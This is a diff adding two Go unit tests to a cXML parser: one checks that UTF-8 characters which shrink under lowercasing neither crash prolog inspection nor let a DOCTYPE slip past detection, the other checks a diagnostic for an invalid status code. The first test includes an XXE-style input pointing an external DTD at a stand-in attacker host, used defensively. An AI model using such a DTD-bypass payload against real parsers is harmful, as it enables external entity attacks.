@@ -301,3 +301,61 @@ func TestMIMEHeaderInjectionPrevented(t *testing.T) {
 		t.Fatalf("expected error on CRLF in Content-Type")
 	}
 }
+
+func TestInspectPrologUTF8ShrinkNoPanic(t *testing.T) {
+	// U+0130 ('İ', 2 UTF-8 bytes) and U+212A ('K', 3 UTF-8 bytes) shrink to 1 byte under bytes.ToLower.
+	raw := `<?xml version="1.0" encoding="UTF-8"?>
+<cXML payloadID="tr-1" timestamp="2026-12-10T01:00:00Z">
+  <Header>
+    <From><Credential domain="NetworkId"><Identity>BUYER</Identity></Credential></From>
+    <To><Credential domain="NetworkId"><Identity>SUPP</Identity></Credential></To>
+    <Sender><Credential domain="NetworkId"><Identity>BUYER</Identity></Credential></Sender>
+  </Header>
+  <Request deploymentMode="production">
+    <OrderRequest>
+      <OrderRequestHeader orderID="PO-İSTANBUL-K1" orderDate="2026-12-10" type="new" orderType="regular">
+        <Total><Money currency="USD">10.00</Money></Total>
+      </OrderRequestHeader>
+      <ItemOut quantity="1" lineNumber="1">
+        <ItemID><SupplierPartID>SKU-1</SupplierPartID></ItemID>
+        <ItemDetail><UnitPrice><Money currency="USD">10.00</Money></UnitPrice><Description xml:lang="en">İstanbul Kelvin İİİİİİ</Description><UnitOfMeasure>EA</UnitOfMeasure></ItemDetail>
+      </ItemOut>
+    </OrderRequest>
+  </Request>
+</cXML>`
+	if _, err := cxml.InspectProlog([]byte(raw)); err != nil {
+		t.Fatalf("InspectProlog panicked or failed on UTF-8 shrink chars: %v", err)
+	}
+	if _, err := cxml.Parse([]byte(raw), cxml.ParseOptions{}); err != nil {
+		t.Fatalf("Parse failed on UTF-8 shrink chars: %v", err)
+	}
+
+	// Comment/PI containing İ before DOCTYPE must still detect DOCTYPE without offset desync.
+	dtdBypass := `<!-- İstanbul K İİİ --><!DOCTYPE cXML SYSTEM "http://attacker.example/evil.dtd"><cXML payloadID="tr-2" timestamp="t"><Request><ProfileRequest/></Request></cXML>`
+	if _, err := cxml.InspectProlog([]byte(dtdBypass)); !errors.Is(err, cxml.ErrDTDProhibited) {
+		t.Fatalf("expected ErrDTDProhibited after UTF-8 shrink comment, got %v", err)
+	}
+}
+
+func TestInvalidStatusCodeDiagnostic(t *testing.T) {
+	raw := `<?xml version="1.0" encoding="UTF-8"?>
+<cXML payloadID="st-bad" timestamp="2026-12-10T01:00:00Z">
+  <Response>
+    <Status code="not-a-number" text="Oops"/>
+  </Response>
+</cXML>`
+	doc, err := cxml.Parse([]byte(raw), cxml.ParseOptions{})
+	if err != nil {
+		t.Fatalf("Parse unexpected err: %v", err)
+	}
+	var found bool
+	for _, d := range doc.Diagnostics {
+		if d.Code == "ERR_INVALID_STATUS_CODE" && d.Severity == "error" {
+			found = true
+			break
+		}
+	}
+	if !found {
+		t.Fatalf("expected ERR_INVALID_STATUS_CODE diagnostic, got %+v", doc.Diagnostics)
+	}
+}
